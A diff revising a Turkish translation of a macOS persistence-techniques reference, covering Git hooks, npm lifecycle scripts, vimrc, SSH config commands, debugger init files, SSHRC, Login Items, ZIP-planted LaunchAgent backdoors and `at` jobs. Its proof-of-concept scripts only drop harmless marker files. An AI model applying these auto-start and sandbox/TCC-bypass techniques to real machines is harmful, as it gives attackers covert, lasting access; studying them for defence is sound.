-Tek kullanımlık bir test hesabında, `karabiner.json` içindeki seçili profilin `complex_modifications.rules` dizisine bu kural nesnesini ekleyin ve profilin geri kalanını koruyun. Zararsız bir marker oluşturmak için F18'e basın, ardından bu kuralı ve marker'ı kaldırın. F18'i seçmek, normal bir yazma tuşunun yerine kullanılmasını önler:
+Tek kullanımlık bir test hesabında, profilin geri kalanını koruyarak bu kural nesnesini seçili profilin `complex_modifications.rules` dizisine, `karabiner.json` içinde ekleyin. Zararsız bir işaretçi oluşturmak için F18'e basın, ardından bu kuralı ve işaretçiyi kaldırın. F18'i seçmek, sıradan bir yazma tuşunun işlevini değiştirmekten kaçınır:
 
 ```json
 {
@@ -805,15 +805,15 @@ Tek kullanımlık bir test hesabında, `karabiner.json` içindeki seçili profil
 }
 ```
 
-Karabiner-Elements, macOS 26.5.2 test makinesinde `/Applications` dizinine yüklenmemişti; bu nedenle bu, yerel bir çalışma zamanı sonucu değil, dokümantasyona dayalı bir PoC'dir.
+Karabiner-Elements, macOS 26.5.2 test makinesindeki `/Applications` dizinine yüklenmemişti; bu nedenle bu, yerel çalışma zamanı sonucu değil, belgelere dayalı bir PoC'dir.
 
-### Yerel bir depodaki Git hooks
+### <span class="translation-source-anchor" id="git-hooks-in-a-local-repository"></span>Yerel bir depodaki Git kancaları
 
-- **Yazma hedefi:** `<repo>/.git/hooks/post-checkout` gibi yürütülebilir bir hook. `core.hooksPath` önceden ayarlanmışsa bunun yerine yapılandırılmış dizini kullanın. Normal bir izlenen kaynak dosya olarak commit edilen hook, clone'a otomatik olarak yüklenmez.
-- **Tetikleyici:** İlgili Git işlemi. Örneğin `post-checkout`, `git checkout` veya `git switch` sonrasında çalışır; clone veya worktree oluşturma sonrasında da çalışabilir. [Git'in hook başvuru sayfası](https://git-scm.com/docs/githooks) olayları ve yürütülebilir bit gereksinimini listeler; [`core.hooksPath`](https://git-scm.com/docs/git-config#Documentation/git-config.txt-corehooksPath) arama dizinini değiştirir.
-- **Yürütme kimliği:** Git'i çalıştıran hesap. Hook yalnızca deponun etkin hooks dizinine aktör tarafından yazılabiliyorsa ve kullanıcı daha sonra ilgili Git işlemini gerçekleştirirse çalışabilir.
+- **Yazma hedefi:** `<repo>/.git/hooks/post-checkout` gibi yürütülebilir bir kanca. `core.hooksPath` önceden ayarlanmışsa bunun yerine yapılandırılmış dizini kullanın. Sıradan, izlenen bir kaynak dosya olarak depoya kaydedilen kanca, klona otomatik olarak yüklenmez.
+- **Tetikleyici:** İlgili Git işlemi. Örneğin `post-checkout`, `git checkout` veya `git switch` sonrasında çalışır; klon veya çalışma ağacı oluşturma sonrasında da çalışabilir. [Git'in kanca başvurusu](https://git-scm.com/docs/githooks), olayları ve yürütülebilir dosya biti gereksinimini listeler; [`core.hooksPath`](https://git-scm.com/docs/git-config#Documentation/git-config.txt-corehooksPath) ise arama dizinini değiştirir.
+- **Yürütme kimliği:** Git'i çalıştıran hesap. Kanca yalnızca deponun etkin kancalar dizini işlemi yapan kullanıcı tarafından yazılabiliyorsa ve kullanıcı daha sonra ilgili Git işlemini gerçekleştirirse çalışabilir.
 
-Yalnızca bir işaretleyici oluşturan bu PoC, tamamen geçici bir depo oluşturur, bir hook yükler ve bir branch'e geçiş yapar. macOS 26.5.2'de Apple Git 2.50.1 ile başarıyla çalıştırılmıştır:
+Yalnızca işaretçi oluşturan bu PoC, tümüyle tek kullanımlık bir depo oluşturur, bir kanca yükler ve dal değiştirir. macOS 26.5.2'de Apple Git 2.50.1 ile başarıyla çalıştırılmıştır:
 
 ```bash
 lab=$(mktemp -d)
@@ -830,12 +830,12 @@ test -e "$lab/ran" && echo 'post-checkout fired'
 rm -r "$lab"
 ```
 
-### Bir projedeki npm lifecycle scripts
+### <span class="translation-source-anchor" id="npm-lifecycle-scripts-in-a-project"></span>Bir projedeki npm yaşam döngüsü betikleri
 
-- **Yazma hedefi:** Yazılabilir bir projenin `package.json` dosyasındaki `scripts` map'i veya kullanıcının lifecycle script'ini çalıştıracağı yüklü bir dependency paketi. Bu, geliştirme iş akışına ait bir hook'tur; bir dizini açmakla çalışmaz.
-- **Tetikleyici ve kimlik:** Lifecycle scripts'e izin veren sonraki bir `npm install` veya `npm ci`, `preinstall`, `install` ve `postinstall` script'lerini npm'i çalıştıran kullanıcı olarak çalıştırır. Sıradan bir `npm run <name>` komutu da eşleşen `pre<name>` ve `post<name>` script'lerini çalıştırır. [npm'in lifecycle referansı](https://docs.npmjs.com/cli/v11/using-npm/scripts) olayları listeler; [`ignore-scripts`](https://docs.npmjs.com/cli/v11/commands/npm-install#ignore-scripts), install lifecycle scripts'lerini devre dışı bırakabilir. Sürüm ve ilke ayarları izin verilenleri değiştirebilir; bu nedenle hedef npm sürümünü kontrol edin.
+- **Yazma hedefi:** Yazılabilir bir projenin `scripts` dosyasındaki `package.json` eşlemesi veya kullanıcının yaşam döngüsü betiğini çalıştıracağı yüklü bir bağımlılık paketi. Bu, geliştirme iş akışında kullanılan bir kancadır; bir dizini açmakla çalıştırılmaz.
+- **Tetikleyici ve kimlik:** Yaşam döngüsü betiklerine izin verilen daha sonraki bir `npm install` veya `npm ci` komutu, `preinstall`, `install` ve `postinstall` betiklerini npm'yi çalıştıran kullanıcı hesabıyla yürütür. Sıradan bir `npm run <name>` komutu, eşleşen `pre<name>` ve `post<name>` betiklerini de çalıştırır. [npm'nin yaşam döngüsü başvurusu](https://docs.npmjs.com/cli/v11/using-npm/scripts) olayları listeler; [`ignore-scripts`](https://docs.npmjs.com/cli/v11/commands/npm-install#ignore-scripts), yükleme yaşam döngüsü betiklerinin çalışmasını engelleyebilir. Sürüm ve ilke ayarları izin verilenleri değiştirebilir; bu nedenle hedef npm sürümünü kontrol edin.
 
-Bu yalnızca işaretleyici kullanan PoC, yerel npm ile, geçici ve boş bir dizinde çalıştırıldı. Dependency'leri indirmez veya kullanıcının projesini değiştirmez:
+Yalnızca işaretleyici kullanan bu PoC, yerel npm ile geçici ve boş bir dizinde çalıştırıldı. Bağımlılıkları indirmez veya kullanıcının projesini değiştirmez:
 
 ```bash
 lab=$(mktemp -d)
@@ -848,15 +848,15 @@ test -e "$lab/marker-preinstall" && test -e "$lab/marker-postinstall" && echo 'b
 rm -r "$lab"
 ```
 
-Bu, Python yorumlayıcısının başlangıç dosyalarından farklıdır: npm'in ilgili install veya run işlemini gerçekleştirmesi gerekirken Python `site` kodu, yorumlayıcı olağan şekilde başlatıldığında yüklenebilir. Genel `Makefile` hedefleri ve build görev tanımları da benzer şekilde, kullanıcının veya önceden yapılandırılmış bir aracın ilgili hedefi çalıştırmasını gerektirir; bunlar ayrı işletim sistemi auto-start yolları değildir.
+Bu, Python yorumlayıcısının başlangıç dosyalarından farklıdır: npm ilgili yükleme veya çalıştırma eylemini gerçekleştirmelidir; Python `site` kodu ise yorumlayıcı olağan şekilde çağrıldığında yüklenebilir. Genel `Makefile` hedefleri ve derleme görevi tanımları da benzer şekilde, kullanıcının veya önceden yapılandırılmış bir aracın bu hedefi çağırmasını gerektirir; bunlar ayrı işletim sistemi otomatik başlatma yolları değildir.
 
-### Vim başlangıç yapılandırması
+### <span class="translation-source-anchor" id="vim-startup-configuration"></span>Vim başlangıç yapılandırması
 
-- **Yazma hedefi:** Vim'i başlatacak kullanıcının `~/.vimrc` dosyası (veya Vim'in başlatma sırasına göre seçilen başka bir başlangıç dosyası). [Vim'in başlangıç referansı](https://vimhelp.org/starting.txt.html) dosyayı ve `VIMINIT`/`EXINIT` geçersiz kılma seçeneklerini açıklar.
-- **Tetikleyici:** Bu yapılandırmayı yükleyen sonraki olağan Vim başlangıcı. Vim'in `-u NONE` seçeneği kullanıcı vimrc dosyasını atlar. Bu, işletim sistemi oturum açma tetikleyicisi değil, düzenleyiciye özgü bir çalıştırmadır.
-- **Çalıştırma kimliği:** Vim kullanıcısının hesabı.
+- **Yazma hedefi:** Vim'i başlatacak kullanıcı için `~/.vimrc` (veya Vim'in başlatma sırasına göre seçtiği başka bir başlangıç dosyası). [Vim'in başlangıç başvurusu](https://vimhelp.org/starting.txt.html), dosyayı ve `VIMINIT`/`EXINIT` geçersiz kılma değişkenlerini açıklar.
+- **Tetikleyici:** Bu yapılandırmayı yükleyen sonraki olağan Vim başlangıcı. Vim'in `-u NONE` seçeneği kullanıcı vimrc dosyasını atlar. Bu, işletim sistemi oturum açma tetikleyicisi değil, düzenleyiciye özgü bir yürütmedir.
+- **Yürütme kimliği:** Vim kullanıcısının hesabı.
 
-Aşağıdaki yalıtılmış PoC, macOS'un `/usr/bin/vim` dosyası üzerinde çalıştırıldı; gerçek Vim tercihlerini veya açık belgeleri yazmaz:
+Aşağıdaki yalıtılmış PoC, macOS'un `/usr/bin/vim` uygulamasıyla çalıştırıldı; gerçek Vim tercihlerini veya açık belgeleri yazmaz:
 
 ```bash
 lab=$(mktemp -d)
@@ -866,15 +866,15 @@ test -e "$lab/marker" && echo 'vimrc fired'
 rm -r "$lab"
 ```
 
-Neovim'in ayrı bir kullanıcı yapılandırma yolu olan `$XDG_CONFIG_HOME/nvim/init.lua` veya `init.vim` bulunur ve [başlangıç belgelerine](https://neovim.io/doc/user/starting/) göre `plugin/` çalışma zamanı dizinlerindeki script'leri de yükler. Neovim, macOS 26.5.2 test makinesine yüklenmemişti; bu nedenle bu varyant burada çalıştırılmadı.
+Neovim'in ayrı bir kullanıcı yapılandırma yolu vardır: `$XDG_CONFIG_HOME/nvim/init.lua` veya `init.vim`. Ayrıca [başlangıç belgelerine](https://neovim.io/doc/user/starting/) göre `plugin/` çalışma zamanı dizinlerindeki betikleri de yükler. Neovim, macOS 26.5.2 test makinesinde kurulu olmadığından bu varyant orada çalıştırılmadı.
 
-### SSH client yapılandırma komutları
+### <span class="translation-source-anchor" id="ssh-client-configuration-commands"></span>SSH istemcisi yapılandırma komutları
 
-- **Yazma hedefi:** `~/.ssh/config` veya bu dosyanın zaten dahil ettiği başka bir dosya. Bu bir **client** yapılandırma dosyasıdır; aşağıda açıklanan sunucu tarafındaki `~/.ssh/rc` dosyasından ayrıdır.
-- **Tetikleyici:** Eşleşen bir `ssh` çağrısı. `Match exec`, client yapılandırmasını değerlendirirken yerel bir komut çalıştırır; bağlantı kurmadan yapılandırmayı yazdıran `ssh -G` için bile çalışır. `ProxyCommand`, client eşleşen bir bağlantı kurarken çalışır. `LocalCommand` yalnızca başarılı bir bağlantıdan sonra çalışır ve `PermitLocalCommand yes` gerektirir (varsayılan değer `no`'dur). Bunların zamanlamaları ve ön koşulları farklıdır; tek başına yazma işlemi bunları çalıştırmaz. OpenSSH'nin upstream [ `ssh_config(5)`](https://github.com/openssh/openssh-portable/blob/master/ssh_config.5) belgesine bakın.
-- **Çalıştırma kimliği:** `ssh` çalıştıran yerel kullanıcı. Eşleşen bir host, uygulanabilir bir yapılandırma dosyası ve gerekli bağlantı koşulları sağlanmalıdır. `ssh -F` farklı bir yapılandırma dosyası seçebilir.
+- **Yazma hedefi:** `~/.ssh/config` veya bu dosyanın zaten içerdiği başka bir dosya. Bu bir **istemci** yapılandırma dosyasıdır; aşağıda açıklanan sunucu tarafındaki `~/.ssh/rc` dosyasından ayrıdır.
+- **Tetikleyici:** Eşleşen bir `ssh` çağrısı. `Match exec`, istemci yapılandırmasını değerlendirirken yerel bir komut çalıştırır; buna bağlantı kurmadan yapılandırmayı yazdıran `ssh -G` de dahildir. `ProxyCommand`, istemci eşleşen bir bağlantıyı kurarken çalışır. `LocalCommand` yalnızca başarılı bir bağlantıdan sonra çalışır ve `PermitLocalCommand yes` ayarını gerektirir (varsayılan değer `no`). Bunların zamanlamaları ve ön koşulları farklıdır; yalnızca dosyaya yazmak bunları çalıştırmaz. Üst kaynaktaki [OpenSSH `ssh_config(5)`](https://github.com/openssh/openssh-portable/blob/master/ssh_config.5) belgesine bakın.
+- **Yürütme kimliği:** `ssh` komutunu çalıştıran yerel kullanıcı. Eşleşen bir ana makine, uygulanabilir bir yapılandırma dosyası ve gerekli bağlantı koşulları gerekir. `ssh -F` farklı bir yapılandırma dosyası seçebilir.
 
-Yalnızca işaretleyici içeren bu PoC, macOS 26.5.2'de Apple'ın SSH client'ı ile çalıştırıldı. `-G`, ağ bağlantısı kurmadan veya kullanıcının gerçek SSH yapılandırmasını okumadan `Match exec`'i çalıştırır:
+Yalnızca işaretleyici kullanan bu PoC, macOS 26.5.2'de Apple'ın SSH istemcisiyle çalıştırıldı. `-G`, ağ bağlantısı kurmadan veya kullanıcının gerçek SSH yapılandırmasını okumadan `Match exec` davranışını sınar:
 
 ```bash
 lab=$(mktemp -d)
@@ -887,12 +887,12 @@ test -e "$lab/marker" && echo 'Match exec fired'
 rm -r "$lab"
 ```
 
-### Debugger başlatma dosyaları
+### <span class="translation-source-anchor" id="debugger-initialization-files"></span>Hata ayıklayıcı başlatma dosyaları
 
-- **Yazma hedefi:** `~/.lldbinit` veya `~/.lldbinit-lldb` gibi önceliği daha yüksek uygulamaya özgü dosya. LLDB, hata ayıklayıcı başlatıldığında bu dosyalardan birini okur. Geçerli dizindeki `.lldbinit` varsayılan olarak **çalıştırılmaz**; kullanıcının `target.load-cwd-lldbinit` seçeneğini etkinleştirmesi veya `--local-lldbinit` parametresini geçmesi gerekir. [LLDB kılavuzuna](https://lldb.llvm.org/man/lldb.html) bakın.
-- **Tetikleyici ve kimlik:** Kullanıcı LLDB'yi `--no-lldbinit` olmadan başlatır; komutlar o kullanıcı olarak çalışır. Bir projeyi açmak, projenin `.lldbinit` dosyasının çalışacağı anlamına gelmez.
+- **Hedef dosya:** `~/.lldbinit` veya `~/.lldbinit-lldb` gibi önceliği daha yüksek, uygulamaya özel dosya. LLDB, hata ayıklayıcı başlatılırken bu dosyalardan birini okur. Geçerli dizindeki `.lldbinit` varsayılan olarak **çalıştırılmaz** ; kullanıcının `target.load-cwd-lldbinit` seçeneğini etkinleştirmesi veya `--local-lldbinit` parametresini geçmesi gerekir. [LLDB kılavuzuna](https://lldb.llvm.org/man/lldb.html) bakın.
+- **Tetikleyici ve kimlik:** Kullanıcı LLDB'yi `--no-lldbinit` olmadan başlatır; komutlar bu kullanıcı olarak çalışır. Yalnızca bir projeyi açmak, projenin `.lldbinit` dosyasının çalıştırılacağı anlamına gelmez.
 
-Aşağıdaki yalnızca işaretleyici içeren test, yalıtılmış bir home dizini ve çalışma diziniyle macOS 26.5.2'deki LLDB üzerinde çalıştırıldı:
+Aşağıdaki yalnızca işaretleyiciler kullanan test, yalıtılmış bir ana dizin ve çalışma diziniyle macOS 26.5.2 üzerinde LLDB'ye karşı çalıştırıldı:
 
 ```bash
 lab=$(mktemp -d)
@@ -902,56 +902,56 @@ test -e "$lab/marker" && echo 'lldbinit fired'
 rm -r "$lab"
 ```
 
-For **GDB**, [upstream başlangıç belgeleri](https://sourceware.org/gdb/current/onlinedocs/gdb.html/Startup.html) macOS'te önce `$HOME/Library/Preferences/gdb/gdbinit`, ardından `~/.gdbinit` dosyasını listeler. Geçerli dizindeki `.gdbinit`, [auto-load safe path](https://sourceware.org/gdb/current/onlinedocs/gdb.html/Auto_002dloading-safe-path.html) denetimine tabidir; `-nx`/`-nh` ise başlatma dosyalarını devre dışı bırakır. Test Mac'inde GDB kurulu olmadığından bu varyant yerel olarak çalıştırılmadı.
+**GDB** için [upstream başlangıç belgelerinde](https://sourceware.org/gdb/current/onlinedocs/gdb.html/Startup.html) macOS'ta önce `$HOME/Library/Preferences/gdb/gdbinit`, ardından `~/.gdbinit` listeleniyor. Geçerli dizindeki `.gdbinit`, [otomatik yükleme güvenli yolu](https://sourceware.org/gdb/current/onlinedocs/gdb.html/Auto_002dloading-safe-path.html) kuralına tabidir; `-nx`/`-nh` ise başlatma dosyalarının yüklenmesini engeller. Test Mac'ine GDB yüklenmediğinden bu seçenek yerel olarak çalıştırılmadı.
 
 ### SSHRC
 
-Yazı: [https://theevilbit.github.io/beyond/beyond_0006/](https://theevilbit.github.io/beyond/beyond_0006/)<sup>[[14]](#references)</sup>
+Açıklama: [https://theevilbit.github.io/beyond/beyond_0006/](https://theevilbit.github.io/beyond/beyond_0006/)<sup>[[14]](#references)</sup>
 
-- Sandbox'ı bypass etmek için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - Ancak ssh'nin etkinleştirilmiş ve kullanılıyor olması gerekir
-- TCC bypass: [✅](https://emojipedia.org/check-mark-button)
-  - SSH kullanımı FDA erişimine sahip olabilir
+- Sandbox'ı atlatmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+  - Ancak ssh'nin etkinleştirilip kullanılması gerekir
+- TCC'yi atlatma: [✅](https://emojipedia.org/check-mark-button)
+  - SSH, Tam Disk Erişimi elde etmek için kullanılırdı
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-12"></span>Konum
 
 - **`~/.ssh/rc`**
-  - **Tetikleyici**: ssh ile oturum açma
+  - **Tetikleyici**: ssh ile giriş yapma
 - **`/etc/ssh/sshrc`**
-  - Root gerekir
-  - **Tetikleyici**: ssh ile oturum açma
+  - Root yetkisi gerekir
+  - **Tetikleyici**: ssh ile giriş yapma
 
 > [!CAUTION]
-> ssh'yi etkinleştirmek için Full Disk Access gerekir:
+> ssh'yi etkinleştirmek için Tam Disk Erişimi gerekir:
 >
 > ```bash
 > sudo systemsetup -setremotelogin on
 > ```
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-9"></span>Açıklama ve İstismar
 
-Varsayılan olarak, `/etc/ssh/sshd_config` içinde `PermitUserRC no` ayarlanmadığı sürece, bir kullanıcı **SSH üzerinden oturum açtığında** **`/etc/ssh/sshrc`** ve **`~/.ssh/rc`** betikleri çalıştırılır.<sup>[[14]](#references)</sup>
+Varsayılan olarak, `/etc/ssh/sshd_config` dosyasında `PermitUserRC no` ayarı bulunmadığı sürece, bir kullanıcı **SSH ile giriş yaptığında** **`/etc/ssh/sshrc`** ve **`~/.ssh/rc`** çalıştırılır.<sup>[[14]](#references)</sup>
 
-### **Login Items**
+### <span class="translation-source-anchor" id="login-items"></span>**Giriş Öğeleri**
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0003/](https://theevilbit.github.io/beyond/beyond_0003/)<sup>[[15]](#references)</sup>
+Açıklama: [https://theevilbit.github.io/beyond/beyond_0003/](https://theevilbit.github.io/beyond/beyond_0003/)<sup>[[15]](#references)</sup>
 
-- sandbox bypass için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - Ancak `osascript` komutunu argümanlarla çalıştırmanız gerekir
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Sandbox'ı atlatmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+  - Ancak `osascript`'i bağımsız değişkenlerle çalıştırmanız gerekir
+- TCC atlatma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konumlar
+#### <span class="translation-source-anchor" id="locations-3"></span>Konumlar
 
-- **Kayıtlı login-item yardımcı uygulaması:** `<MainApp>.app/Contents/Library/LoginItems/<Helper>.app` (yaygın paketlenmiş konum).
-  - **Tetikleyici:** Kayıt işlemi yardımcı uygulamayı hemen başlatabilir; onay durumuna bağlı olarak sonraki kullanıcı oturum açma işlemlerinde de başlatır.
-- **Kayıtlı paketlenmiş agent/daemon:** `<MainApp>.app/Contents/Library/LaunchAgents/<name>.plist` veya `Contents/Library/LaunchDaemons/<name>.plist`.
-  - **Tetikleyici:** Onaylanmış bir agent, kayıt sırasında ve sonraki oturum açma işlemlerinde başlatılabilir; onaylanmış bir daemon ise sistem açılışında başlatılır. Bir daemon için yönetici onayı gerekir.
+- **Kayıtlı oturum açma öğesi yardımcı uygulaması:** `<MainApp>.app/Contents/Library/LoginItems/<Helper>.app` (yaygın paket konumu).
+  - **Tetikleyici:** Kayıt işlemi yardımcı uygulamayı hemen başlatabilir; uygulama daha sonraki kullanıcı oturum açmalarında da onaya bağlı olarak başlatılır.
+- **Kayıtlı paket ajanı/arka plan hizmeti:** `<MainApp>.app/Contents/Library/LaunchAgents/<name>.plist` veya `Contents/Library/LaunchDaemons/<name>.plist`.
+  - **Tetikleyici:** Onaylanmış bir ajan kayıt sırasında ve sonraki oturum açmalarda başlatılabilir; onaylanmış bir arka plan hizmeti ise açılışta başlatılır. Arka plan hizmeti için yönetici onayı gerekir.
 
-#### Açıklama
+#### <span class="translation-source-anchor" id="description-3"></span>Açıklama
 
-Kullanıcılar, **System Settings → General → Login Items & Extensions** bölümünde oturum açma ve arka plan öğelerini inceleyebilir. macOS 13 ve sonraki sürümler, paketlenmiş login item'ları, launch agent'ları ve launch daemon'ları kaydetmek için [`SMAppService`](https://developer.apple.com/documentation/servicemanagement/smappservice) sağlar. [`register()` davranışı](https://developer.apple.com/documentation/servicemanagement/smappservice/register%28%29), türe ve onay durumuna göre değişir. **Bir yardımcı uygulamayı app bundle içine yazmak, yeni bir login item kaydetmek için yeterli değildir.** Öte yandan, önceden kaydedilmiş bir yardımcı uygulamanın çalıştırılabilir dosyası yazılabiliyorsa, bu dosyanın değiştirilmesi yeni bir kayıt gerektirmeden sonraki başlatılmasını etkileyebilir; önce gerçek yolu ve code-signing kontrollerini doğrulayın.
+**Sistem Ayarları → Genel → Giriş Öğeleri ve Uzantılar** bölümünde kullanıcılar oturum açma ve arka plan öğelerini inceleyebilir. macOS 13 ve sonraki sürümlerde, paketlenmiş oturum açma öğelerini, başlatma ajanlarını ve arka plan hizmetlerini kaydetmek için [`SMAppService`](https://developer.apple.com/documentation/servicemanagement/smappservice) kullanılabilir. [`register()` davranışı](https://developer.apple.com/documentation/servicemanagement/smappservice/register%28%29), türe ve onay durumuna göre değişir. **Bir yardımcı uygulamayı uygulama paketine yazmak, yeni bir oturum açma öğesini kaydetmek için yeterli değildir.** Buna karşılık, önceden kaydedilmiş bir yardımcı uygulamanın yürütülebilir dosyası yazılabilir durumdaysa, bu dosyanın değiştirilmesi yeni bir kayıt yapılmadan sonraki başlatmayı etkileyebilir; önce gerçek yolu ve kod imzası denetimlerini doğrulayın.
 
-Aşağıdaki yöntem, Mac'teki paketlenmiş yardımcı uygulamaları aramak için salt okunur bir yoldur; hiçbirini kaydetmez veya başlatmaz:
+Aşağıdaki yöntem, Mac'te paketlenmiş yardımcı uygulamaları aramak için salt okunur bir yoldur; bunların hiçbirini kaydetmez veya başlatmaz:
 
 ```bash
 find /Applications -path '*/Contents/Library/LoginItems/*.app' -o \
@@ -959,9 +959,9 @@ find /Applications -path '*/Contents/Library/LoginItems/*.app' -o \
   -path '*/Contents/Library/LaunchDaemons/*.plist' 2>/dev/null
 ```
 
-Bundle edilmiş bir launch plist için `BundleProgram` değerini [Apple'ın Service Management geçiş kılavuzunda](https://developer.apple.com/documentation/servicemanagement/updating-helper-executables-from-earlier-versions-of-macos) belirtildiği gibi **uygulama paketi kök dizinine göre** çözümleyin (örneğin `Contents/MacOS/Helper`). Araştırma Mac'inde salt okunur bir `/Applications` envanteri, paketlenmiş 14 yardımcı girdisi ve beş `BundleProgram` bildirimi buldu; beş hedefin tamamı çözümlendi ve ikisi kullanıcı tarafından yazılabilirlik denetimini geçti. Bu denetim, yardımcı programlardan herhangi birinin kayıtlı, etkin, imza doğrulamasından sonra çalıştırılabilir veya bir sandbox tarafından erişilebilir olduğunu **kanıtlamaz**. `sfltool dumpbtm` bu Mac'te adlandırılmış 150 kayıt listeledi; bu bir inceleme aracıdır, her kaydın çalıştığını gösteren bir test değildir.
+Paketlenmiş bir başlatma plist'i için `BundleProgram` değerini **uygulama paketi köküne göre** çözümleyin (örneğin `Contents/MacOS/Helper`), [Apple'ın Service Management geçiş kılavuzunda](https://developer.apple.com/documentation/servicemanagement/updating-helper-executables-from-earlier-versions-of-macos) belirtildiği gibi. Araştırma Mac'indeki salt okunur bir `/Applications` envanterinde 14 paketlenmiş yardımcı uygulama girdisi ve beş `BundleProgram` bildirimi bulundu; beş hedefin tümü çözümlendi ve ikisinin kullanıcı tarafından yazılabilir olduğu doğrulandı. Bu denetim, iki yardımcı uygulamadan herhangi birinin kayıtlı, etkin, imza doğrulamasından sonra çalıştırılabilir veya sandbox tarafından erişilebilir olduğunu **kanıtlamaz** . `sfltool dumpbtm`, bu Mac'te adı belirtilen 150 kayıt listeledi; bu, inceleme amaçlı bir araçtır ve her kaydın çalıştığını göstermez.
 
-Eski login item'lar Apple events aracılığıyla da yönetilebilir. Bunları komut satırından listelemek, eklemek ve kaldırmak mümkündür; ancak ekleme, kullanıcının kalıcı login yapılandırmasını değiştirir ve Automation onayı gerektirebilir:<sup>[[15]](#references)</sup>
+Eski oturum açma öğeleri Apple etkinlikleri aracılığıyla da yönetilebilir. Komut satırından bunları listelemek, eklemek ve kaldırmak mümkündür; ancak ekleme, kullanıcının kalıcı oturum açma yapılandırmasını değiştirir ve Otomasyon onayı gerektirebilir:<sup>[[15]](#references)</sup>
 
 ```bash
 #List all items:
@@ -974,52 +974,52 @@ osascript -e 'tell application "System Events" to make login item at end with pr
 osascript -e 'tell application "System Events" to delete login item "itemname"'
 ```
 
-`~/Library/Application Support/com.apple.backgroundtaskmanagementagent`, dosya yazarak payload yüklemek için desteklenen bir konum değil, bir uygulama ayrıntısıdır. Eski `SMLoginItemSetEnabled` API'si, yeni yardımcılar için `SMAppService` ile değiştirilmiştir; sayfada daha önce belirtilen `/var/db/com.apple.xpc.launchd/loginitems.501.plist` yolu, macOS 26.5.2 test makinesinde yoktu. Modern login item'ları değerlendirirken varsayılan bir veritabanı yoluna değil, kayıt API'sine ve sistem arayüzünün durumuna bakın.
+`~/Library/Application Support/com.apple.backgroundtaskmanagementagent` bir uygulama ayrıntısıdır; yalnızca bir dosya yazarak buraya yük kurmak desteklenmez. Eski `SMLoginItemSetEnabled` API'sinin yerini yeni yardımcı uygulamalar için `SMAppService` almıştır; sayfada daha önce belirtilen `/var/db/com.apple.xpc.launchd/loginitems.501.plist` yolu, macOS 26.5.2 test makinesinde mevcut değildi. Modern oturum açma öğelerini değerlendirirken varsayılan bir veritabanı yolunu değil, kayıt API'sini ve sistem arayüzündeki durumu kullanın.
 
-### ZIP as Login Item
+### <span class="translation-source-anchor" id="zip-as-login-item"></span>Oturum Açma Öğesi Olarak ZIP
 
-(Login Items hakkında önceki bölüme bakın; bu bir uzantıdır)
+(Oturum Açma Öğeleri hakkındaki önceki bölüme bakın; bu bir uzantıdır)
 
-Bir **ZIP** dosyasını **Login Item** olarak depolarsanız **`Archive Utility`** dosyayı açar. Örneğin zip dosyası `~/Library` içinde depolanmışsa ve arka kapı içeren **`LaunchAgents/file.plist`** klasörünü barındırıyorsa, bu klasör oluşturulur (varsayılan olarak mevcut değildir) ve plist eklenir. Böylece kullanıcı bir sonraki oturum açışında **plist'te belirtilen arka kapı çalıştırılır**.
+Bir **ZIP** dosyasını **Giriş Öğesi** olarak saklarsanız **`Archive Utility`** dosyayı açar. ZIP dosyası örneğin **`~/Library`** içinde saklanmış ve arka kapı içeren **`LaunchAgents/file.plist`** klasörünü barındırıyorsa, bu klasör oluşturulur (varsayılan olarak mevcut değildir) ve plist dosyası eklenir; böylece kullanıcı bir sonraki oturum açışında **plist dosyasında belirtilen arka kapı çalıştırılır**.
 
-Diğer bir seçenek, `LaunchAgents` klasörü zaten mevcutsa da bu tekniğin çalışması için kullanıcı HOME dizininde **`.bash_profile`** ve **`.zshenv`** dosyalarını oluşturmaktır.
+Diğer bir seçenek de kullanıcı HOME dizininde **`.bash_profile`** ve **`.zshenv`** dosyalarını oluşturmaktır. Böylece LaunchAgents klasörü zaten varsa bu teknik yine de işe yarar.
 
 ### At
 
 Yazı: [https://theevilbit.github.io/beyond/beyond_0014/](https://theevilbit.github.io/beyond/beyond_0014/)<sup>[[16]](#references)</sup>
 
-- Sandbox'ı bypass etmek için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - Ancak **`at`** komutunu **çalıştırmanız** ve etkinleştirilmiş olması gerekir
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Kum havuzunu aşmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+  - Ancak **çalıştırmanız** gerekir: **`at`** ve etkin **olmalıdır**
+- TCC atlatma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-13"></span>Konum
 
-- **`at`** komutunu **çalıştırmanız** ve etkinleştirilmiş olması gerekir
+- **Çalıştırmanız** gerekir: **`at`** ve etkin **olmalıdır**
 
-#### **Açıklama**
+#### <span class="translation-source-anchor" id="description-4"></span>**Açıklama**
 
-`at` görevleri, belirli zamanlarda çalıştırılacak **tek seferlik görevleri zamanlamak** için tasarlanmıştır. Cron işlerinden farklı olarak `at` görevleri, çalıştırıldıktan sonra otomatik olarak kaldırılır. Bu görevlerin sistem yeniden başlatmalarından sonra da kalıcı olduğunu belirtmek önemlidir; bu durum, belirli koşullarda onları potansiyel bir güvenlik riski hâline getirir.<sup>[[16]](#references)</sup>
+`at` görevleri, belirli zamanlarda çalıştırılmak üzere **tek seferlik görevler zamanlamak** için tasarlanmıştır. Cron işlerinden farklı olarak `at` görevleri, çalıştırıldıktan sonra otomatik olarak kaldırılır. Bu görevlerin sistem yeniden başlatmalarından sonra da kalıcı olduğunu ve belirli koşullarda güvenlik riski oluşturabileceğini unutmamak önemlidir.<sup>[[16]](#references)</sup>
 
-Birlikte gelen `com.apple.atrun.plist` dosyasında `Disabled = true` ayarı bulunur, ancak launchd etkin/devre dışı durumuna ilişkin geçerli override'ları ayrı olarak saklar. macOS 26.5.2 test makinesinde `launchctl print-disabled system`, bu plist'teki ayara rağmen `com.apple.atrun` öğesini **etkin** olarak bildirdi. `at` işlerinin çalışacağını öne sürmeden önce geçerli durumu kontrol edin:
